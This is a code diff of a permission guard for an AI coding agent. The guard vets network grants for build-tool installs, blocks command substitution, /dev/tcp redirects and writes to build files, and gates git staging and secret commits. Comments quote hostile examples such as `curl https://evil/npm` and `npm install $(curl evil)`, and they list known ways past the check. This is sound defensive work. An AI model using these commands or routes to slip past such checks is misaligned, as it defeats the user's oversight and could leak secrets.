+  ["mvn", optionSet("-B -q -U -T -e -X -o -f -pl -am -amd -ntp --batch-mode --quiet --update-snapshots --transfer-progress --offline --errors --projects --also-make -DskipTests -Dmaven.test.skip")],
+]);
+
+function isHarmlessOption(tool: string, option: string): boolean {
+  const known = HARMLESS_OPTIONS.get(tool);
+  const name = option.split("=")[0];
+  if (!known) return false;
+  if (known.has(name) || (name.startsWith("--no-") && known.has(`--${name.slice(5)}`))) return true;
+  // Several letters in one: `npm i -DE`, `pip install -qU`. These four take long names after a single dash.
+  return !/^(?:go|gradle|mvn|dotnet)$/.test(tool) && /^-[A-Za-z]{2,4}$/.test(option) && [...option.slice(1)].every((letter) => known.has(`-${letter}`));
+}
+
+/** Options of these tools whose value is a file or a folder, but not something to install. */
+const FILE_VALUE =
+  /^(?:--requirement|--constraint|--target|--cache-dir|--cache|--cache-folder|--dest|--find-links|--index-url|--extra-index-url|--registry|--root)$/;
+
+/** `npm install ./x`, `pip install -e .`, `cargo install --path .`: the build steps of a local folder run, not a
+ *  published package. Go and Deno run none of the project's code when they install. */
+function installsLocalFolder(tool: string, args: string[]): boolean {
+  if (!/^(?:npm|pnpm|yarn|bun|pip3?|pipx|uv|poetry|gem|cargo)$/.test(tool)) return false;
+  for (let index = 0; index < args.length; index++) {
+    const word = args[index];
+    if (tool === "cargo" && /^--path(?:=|$)/.test(word)) return true;
+    // For npm `-f` and `-d` take no value.
+    if (FILE_VALUE.test(word) || (/^(?:pip3?|uv)$/.test(tool) && /^-[rctdf]$/.test(word)) || VALUE_BEFORE_VERB.get(tool)?.test(word)) index++;
+    // `./x`, `/x`, `~/x`, `.[dev]`, `file:x`, and `lib@file:x`; also joined to an option: `--editable=./x`.
+    else if (/^(?:--editable=|-e(?=[./~]))?(?:[^/\s]+@\s*)?(?:\.{1,2}(?:[/[]|$)|~?\/|(?:file|link|portal|workspace):)/.test(word)) return true;
+    // pip reads any other word with a slash as a folder; for npm it is a GitHub name.
+    else if (/^(?:pip3?|pipx)$/.test(tool) && !word.startsWith("-") && word.includes("/") && !word.includes("://")) return true;
+  }
+  return false;
+}
+
+/** A bare build tool asked for one of its downloads. A path (`./gradlew`) can be a project file, so it is not covered. */
+function isDownload(input: string[]): boolean {
+  // `python3 -m pip install` is pip.
+  const words = /^python3?$/.test(input[0] ?? "") && input[1] === "-m" && input[2] === "pip" ? input.slice(2) : input;
+  const [tool, ...args] = words;
+  if (OUTWARD.some(([pattern]) => pattern.test(words.join(" ")))) return false;
+  if (tool === "npx" || tool === "bunx") return isToolRun(args);
+  const allowed = DOWNLOADS.get(tool);
+  if (!allowed) return false;
+  const operands: string[] = [];
+  const starts = () => allowed === PACKAGE_DOWNLOAD && /^(?:create|init)$/.test(operands[0] ?? "");
+  for (let index = 0; index < args.length; index++) {
+    const word = args[index];
+    if (word === "--") {
+      operands.push(...args.slice(index + 1));
+      break;
+    }
+    if (VALUE_BEFORE_VERB.get(tool)?.test(word)) index++;
+    else if (word.startsWith("-")) {
+      // What follows `pnpm create vite` goes to that starter, not to pnpm. npm reads its own options anywhere.
+      if (tool !== "npm" && starts() && operands.length > 1) break;
+      if (!isHarmlessOption(tool, word)) return false;
+    } else {
+      // The same options in dotnet's other spelling, or a file full of them.
+      if (tool === "dotnet" && /^(?:@|\/[\w-]+:)/.test(word)) return false;
+      if (operands.length === 0 && allowed === PACKAGE_DOWNLOAD && /^(?:exec|dlx|x)$/.test(word)) {
+        // Only npm fetches a missing tool for `exec`; pnpm and yarn run one that is already in the project.
+        if (word === "exec" && tool !== "npm") return false;
+        return isToolRun(args.slice(index + 1));
+      }
+      operands.push(word);
+    }
+  }
+  if (tool === "yarn" && operands.length === 0) return true; // `yarn` alone installs
+  // `npm init ./starter` runs a project file.
+  if (starts() && /^[./~$]|:/.test(operands[1] ?? "")) return false;
+  if (installsLocalFolder(tool, args)) return false;
+  return allowed.test(operands.join(" "));
+}
+
+/** Files that change what a later install runs: a program with the name of a tool, anything in a bin folder, or
+ *  the settings of a package manager. `cp up.sh ~/.local/bin/npm; npm ci` starts up.sh. */
+const RUN_BY_AN_INSTALL = new Set([
+  ...DOWNLOADS.keys(),
+  ..."npx bunx corepack node python python3 ruby php java sh bash zsh git ssh curl make cmake cc gcc clang node-gyp .npmrc .yarnrc .yarnrc.yml .pnpmfile.cjs pip.conf".split(" "),
+]);
+
+/** Files whose text an install or a build runs. */
+const BUILD_FILE =
+  /(?:^|\/)(?:package\.json|binding\.gyp|setup\.(?:py|cfg)|pyproject\.toml|build\.rs|(?:build|settings)\.gradle(?:\.kts)?|pom\.xml|[^/]+\.csproj|Directory\.Build\.(?:props|targets)|\.git\/(?:config|hooks\/.+))$/;
+
+function changesWhatInstallsRun(path: string): boolean {
+  const name = path.replace(/\/+$/, "").split("/").pop() ?? "";
+  return /[$`]|(?:^|\/)\.?s?bin(?:\/|$)/.test(path) || RUN_BY_AN_INSTALL.has(name) || RUN_BY_AN_INSTALL.has(name.replace(/\.(?:[cm]?js|py|sh|cmd|exe)$/, ""));
+}
+
+/** True when EVERY part of the command is an install or download by ordinary build tooling, or cannot
+ *  use the internet at all (LOCAL_STEP). No raw network tool, no cloud CLI (including one hidden
+ *  behind a runner such as `npx <tool>`), no command or process substitution, and no other program:
+ *  `node up.js; npm install` and `npm ci && npm run up` run project code, which would get the grant too.
+ *  Every install must also use a bare tool name, not a path.
+ *  Judged on the words of each part — so `curl https://evil/npm` can never masquerade as a build, and
  *  `npm install $(curl evil)` cannot smuggle a command under the grant. Anything that fails these
  *  tests falls back to the normal per-command approval.
  *
  *  WHAT THIS DOES NOT DO — stated because the previous wording ("a laundered or bundled command
  *  cannot ride in on it") was measurably false and an untrue claim in a permission system is itself
- *  a defect. Judging argv[0] is a NAME check, not a capability check:
- *    • It peels exactly ONE runner layer. `npx npx wrangler deploy`, or a runner form not in
- *      RUNNER_PREFIX, is judged on the layer this function can see.
+ *  a defect. Judging the words is a NAME check, not a capability check:
+ *    • `npx <tool>` is refused for the tools RUNS_A_FILE names and when it is given a script file; another tool can still read project code.
  *    • It cannot see inside what it admits. `npm install`, `npx`, `pip install` and a Gradle build
  *      run arbitrary package code (postinstall scripts, build plugins) under whatever grant the
  *      caller then issues. The allowlist bounds WHICH commands get the network, never what they do
@@ -2615,23 +3265,33 @@ function runnerTargetSegment(segment: string): string | null {
  *  Callers must treat a `true` as "this looks like ordinary build tooling", not as "this is safe". */
 export function isDevToolchainOnlyNetwork(command: string): boolean {
   if (/(?:\$|[<>])\(|`|\$\'/.test(command)) return false; // substitution could run anything under the grant
-  let sawToolchainNetwork = false;
-  for (const segment of shellSegments(command)) {
-    if (/(?:^|\s)PATH=/.test(segment) || !isAllowedRunnerForGrant(segment)) return false;
-    if (isCloudDeploySegment(segment)) return false; // cloud deploys keep their per-command prompt
-    // …and a runner may not launder one past that check. This ONLY ever adds a rejection: the
-    // toolchain/network judgement below still runs on the original segment, so `npx tsx script.ts`
-    // and `npx create-react-app app` behave exactly as they do today and the interactive
-    // once-per-session build grant is unchanged for everything except `npx <cloud tool>`.
-    const runnerTarget = runnerTargetSegment(segment);
-    if (runnerTarget !== null && isCloudDeploySegment(runnerTarget)) return false;
-    if (isDevToolchainSegment(segment)) {
-      if (isShellNetworkCommand(segment)) sawToolchainNetwork = true;
-      continue;
+  // Brackets make a function, which can take the name of a build tool, or a subshell.
+  if (/[()]/.test(command.replace(/'[^']*'|"(?:[^"\\]|\\.)*"/g, " "))) return false;
+  const tokens = shellWriteTokens(command, 0);
+  if (!tokens.ok) return false;
+  let sawDownload = false;
+  for (const part of tokens.commands) {
+    if (part.nested.length > 0 || part.danglingRedirect) return false;
+    // bash opens a connection for /dev/tcp/<host>/<port>, and a variable can hold that path.
+    if (part.redirects.some(({ target }) => !/^[\w./@+-]+$/.test(target) || /\/dev\/(?:tcp|udp)\b/.test(target))) return false;
+    let words = part.words;
+    while (/^[A-Za-z_]\w*=/.test(words[0] ?? "")) {
+      if (!HARMLESS_SETTING.test(words[0])) return false;
+      words = words.slice(1);
     }
-    if (isShellNetworkCommand(segment)) return false; // a non-toolchain network segment disqualifies
+    if (part.redirects.some(({ op, target }) => op.includes(">") && (changesWhatInstallsRun(target) || BUILD_FILE.test(target)))) return false;
+    const written = /^(?:cp|mv)$/.test(words[0] ?? "") ? words.slice(-1) : /^tee$/.test(words[0] ?? "") ? words.slice(1) : [];
+    if (written.some((path) => BUILD_FILE.test(path))) return false;
+    if (/^(?:cp|mv|tee|touch)$/.test(words[0] ?? "") && words.slice(1).some(changesWhatInstallsRun)) return false;
+    // `printf -v PATH` sets a variable.
+    if (LOCAL_STEP.test(words[0] ?? "") && !(words[0] === "printf" && words[1]?.startsWith("-v"))) continue;
+    if (VERSION_CHECK.test(words.join(" "))) continue;
+    if (!isDownload(words)) return false;
+    // A cargo build is fine beside an install, but it needs no internet of its own.
+    const verb = words.slice(1).find((word) => !word.startsWith("-")) ?? "";
+    if (!(words[0] === "cargo" && /^(?:build|check)$/.test(verb))) sawDownload = true;
   }
-  return sawToolchainNetwork;
+  return sawDownload;
 }
 
 const OPAQUE_EXEC_MAX_BYTES = 128 * 1024;
@@ -2729,6 +3389,8 @@ export function isFalseGreenTestChange(path: string, proposedContent: string): b
 export default function (pi: ExtensionAPI) {
   let latestUserRequest = "";
   let gitCheckpointApproved = false;
+  /** The request when a user typed it: it can ask for a merge or a rebase without the word commit. */
+  let gitActionRequest = "";
   let gitCheckpointDeclined = false;
   let newTaskPending = true;
 
@@ -2738,6 +3400,7 @@ export default function (pi: ExtensionAPI) {
     // Only interactive/RPC user inputs can grant git checkpoint approval (#153).
     // Extension-sourced or unknown-source inputs always clear prior approval (fail closed).
     gitCheckpointApproved = isUserSource && userAskedForGitCheckpoint(latestUserRequest);
+    gitActionRequest = isUserSource ? latestUserRequest : "";
     if (isUserSource && !event.streamingBehavior && latestUserRequest) {
       gitCheckpointDeclined = false;
       newTaskPending = true;
@@ -2853,7 +3516,10 @@ export default function (pi: ExtensionAPI) {
     },
   });
 
+  // What was already changed when a run with no user started. That is not the run's to undo.
+  let changedBefore: string[] | undefined;
   pi.on("session_start", (_event, ctx) => {
+    changedBefore = ctx.hasUI ? undefined : changedFiles(ctx.cwd);
     vinciResetSandboxPermissions();
     resetSecretVault(); // credentials the user supplied are scoped to one session and never outlive it
     const status = sandboxBackend();
@@ -3301,10 +3967,8 @@ export default function (pi: ExtensionAPI) {
           // only thing that may GRANT (a positive pin fails closed — an unlisted command is refused),
           // and OUTWARD/SYSTEM may only VETO (a negative filter fails open — a gap in it must never
           // become an allow). Neither works alone here: isDevToolchainOnlyNetwork() judges argv[0]
-          // per segment, so on its own it admits `npm publish`, `bun publish` and
-          // `npm install -g typescript` — all of which the veto catches. This is also what makes the
-          // `bun` addition to the OUTWARD publish pattern load-bearing rather than cosmetic: without
-          // it, `bun publish` is inside the allowlist with nothing left to stop it.
+          // per segment, so on its own it admits `npm install -g typescript`, which the veto catches
+          // (publishing is refused by both since CLI-152).
           const netProceeds =
             isDevToolchainOnlyNetwork(netText) && !hasMultipleGuardClasses && !netOutward && !netSystem;
           const held = headlessGate(
@@ -3318,6 +3982,10 @@ export default function (pi: ExtensionAPI) {
                   : "network-other",
             netProceeds ? "proceed" : "escalate",
             netWhy,
+            // An install next to another program is held as a whole; on its own it can go ahead (CLI-152).
+            unattendedPolicyProfile() && !netProceeds && !netOutward && !netSystem && shellSegments(cmd).some((segment) => isDevToolchainOnlyNetwork(segment))
+              ? "The install alone is allowed: run it as a command of its own, and the other steps without the internet."
+              : "",
           );
           if (held) return held;
           // PROCEEDED. Take the same security-scope grant the interactive approval takes — without it
@@ -3375,7 +4043,9 @@ export default function (pi: ExtensionAPI) {
 
       // Broad staging can silently absorb unrelated work from another session. Never do it: exact
       // paths keep the checkpoint reviewable even when the user explicitly asked for a commit.
-      if (isBroadGitStage(riskText)) {
+      const checkpoint = gitCheckpointSteps(cmd, ctx.cwd);
+      const onlyDryRuns = checkpoint.dry > 0 && (riskText.match(/\bgit\b/g) ?? []).length === checkpoint.dry;
+      if ((!onlyDryRuns && isBroadGitStage(riskText)) || checkpoint.steps.some((step) => stagesWholeTree(step.git, step.cwd ?? ctx.cwd))) {
         if (ctx.hasUI) ctx.ui.notify("Vinci kept unrelated changes out of the checkpoint.", "info");
         sendVinciControl(
           pi,
@@ -3388,7 +4058,7 @@ export default function (pi: ExtensionAPI) {
         return { block: true, reason: "Vinci blocked broad git staging. Stage only explicit files from the current task." };
       }
 
-      if (isGitStageOrCommit(riskText) && !gitCheckpointApproved) {
+      if (!gitCheckpointApproved && gitCheckpointSteps(riskText, null).steps.some(({ git }) => !requestAsksForGitAction(gitActionRequest, git))) {
         if (!ctx.hasUI) {
           // [W2 bucket: PROCEED] This gate's own predicate is "the user did not ASK for a checkpoint
           // in this request" (userAskedForGitCheckpoint). Under a work order the order IS the
@@ -3433,6 +4103,15 @@ export default function (pi: ExtensionAPI) {
         }
       }
 
+      // Judged here, before the confirmations below can return early: a yes to deleting a folder is not
+      // a yes to putting a secret file into git (CLI-151).
+      const named = isCommitSecrets(riskText);
+      // Also when one secret is named: a folder beside it can hold another.
+      const scanned = secretsAboutToBeStaged(cmd, ctx.cwd);
+      const staged = { files: scanned.files, unsure: scanned.unsure && !named };
+      const swept = staged.files;
+      const secretQuestion = named || swept.length > 0 || staged.unsure;
+
       // Catastrophic: fixed patterns + a recursive-force rm aimed at / or home — plus the same
       // delete delivered through find's own action (-delete, destructive -exec) on a root/home
       // search root. Only inspected parsed operands so a home path used by an earlier cd does not
@@ -3451,11 +4130,17 @@ export default function (pi: ExtensionAPI) {
       // Dangerous: a recursive-force rm (non-root), a delivered destructive command (find -delete,
       // find -exec rm, xargs rm, shred), or a listed pattern → confirm.
       const danger = confirmedClasses.has("dangerous") ? undefined : DANGEROUS.find(([re]) => re.test(riskText));
-      const deliveryWhy = destructiveDeliveryWhy(riskText);
+      // The network question already showed the whole command with this reason, so a git form is not asked twice.
+      // Nobody can answer in a run with no user, so it may undo its own change to a file, as before. When git
+      // could not say what was changed at the start, no change is known to be the run's own.
+      const before = ctx.hasUI ? undefined : changedBefore;
+      const isOwn = before && ((path: string) => isOwnChange(path, before, ctx.cwd));
+      const delivered = destructiveDeliveryWhy(riskText, ctx.cwd, isOwn);
+      const deliveryWhy = confirmedClasses.has("dangerous") && delivered?.startsWith("git ") ? null : delivered;
       const why = danger
         ? danger[1]
         : isRecursiveForceRm(riskText)
-          ? "recursive force delete (rm -rf)"
+          ? "recursive delete (rm -r)"
           : deliveryWhy;
       if (why) {
         // [W2 bucket: KEEP-BLOCKING] Same class as the network-branch DANGEROUS check above, plus a
@@ -3468,7 +4153,7 @@ export default function (pi: ExtensionAPI) {
           return { block: true, reason: "Blocked — the user declined the risky command. Do not retry it or achieve the same effect another way; do what they asked differently, or ask them." };
         }
         confirmedClasses.add("dangerous");
-        if (!hasMultipleGuardClasses) return commitPendingGrants();
+        if (!hasMultipleGuardClasses && !secretQuestion) return commitPendingGrants();
       }
 
       // Consequential — reaches the real world / changes your whole computer. Confirm with tailored wording.
@@ -3497,14 +4182,13 @@ export default function (pi: ExtensionAPI) {
           return { block: true, reason: `Blocked — the user declined to ${hit[1]}. Don't run this; do what they asked another way, or ask them.` };
         }
         confirmedClasses.add(guardClass);
-        if (!hasMultipleGuardClasses) return commitPendingGrants();
+        if (!hasMultipleGuardClasses && !secretQuestion) return commitPendingGrants();
       }
 
       // Committing secret files → leaks them once pushed. Two ways in: the command NAMES a secret file,
-      // or a BROAD add/commit would sweep an un-gitignored one the user never mentioned.
-      const named = isCommitSecrets(riskText);
-      const swept = !named && isBroadGitStage(riskText) ? secretsAboutToBeStaged(ctx.cwd) : [];
-      if (named || swept.length) {
+      // or a folder, a pattern or `add -u` takes an un-gitignored one the user never mentioned. When git
+      // cannot say which files it takes, that is a question too.
+      if (secretQuestion) {
         if (!ctx.hasUI) {
           // [W2 bucket: KEEP-BLOCKING] Committing a secret is the one action on this list that the
           // worker's own success path makes WORSE: the publisher pushes the task branch and opens a
@@ -3515,8 +4199,8 @@ export default function (pi: ExtensionAPI) {
             pi,
             "commit-secret-files",
             "keep-blocking",
-            "commit secret files to git",
-            `If they shouldn't be in git, add ${swept.length ? swept.join(", ") : "them"} to .gitignore and commit the rest.`,
+            staged.unsure ? "add files to git that Vinci could not check for secrets" : "commit secret files to git",
+            staged.unsure ? "Stage the exact files by name instead." : `If they shouldn't be in git, add ${swept.length ? swept.join(", ") : "them"} to .gitignore and commit the rest.`,
           );
           // `keep-blocking` never returns undefined; the guard is here so a future re-bucketing of
           // this site cannot silently fall through into the interactive branch with no UI.
@@ -3528,7 +4212,9 @@ export default function (pi: ExtensionAPI) {
         const ok = await confirmSafely(
           ctx,
           "Vinci — put secrets into git?",
-          `This would add secret files to git, which leaks them once the repo is pushed:\n\n  ${displayCommand}${which}\n\nAre you sure?`,
+          staged.unsure
+            ? `Vinci can't tell which files this would add to git. Secret files leak once the repo is pushed:\n\n  ${displayCommand}${swept.length ? `\n\nThis could include: ${swept.join(", ")}` : ""}\n\nAre you sure?`
+            : `This would add secret files to git, which leaks them once the repo is pushed:\n\n  ${displayCommand}${which}\n\nAre you sure?`,
           displayCommand,
         );
         if (!ok) {
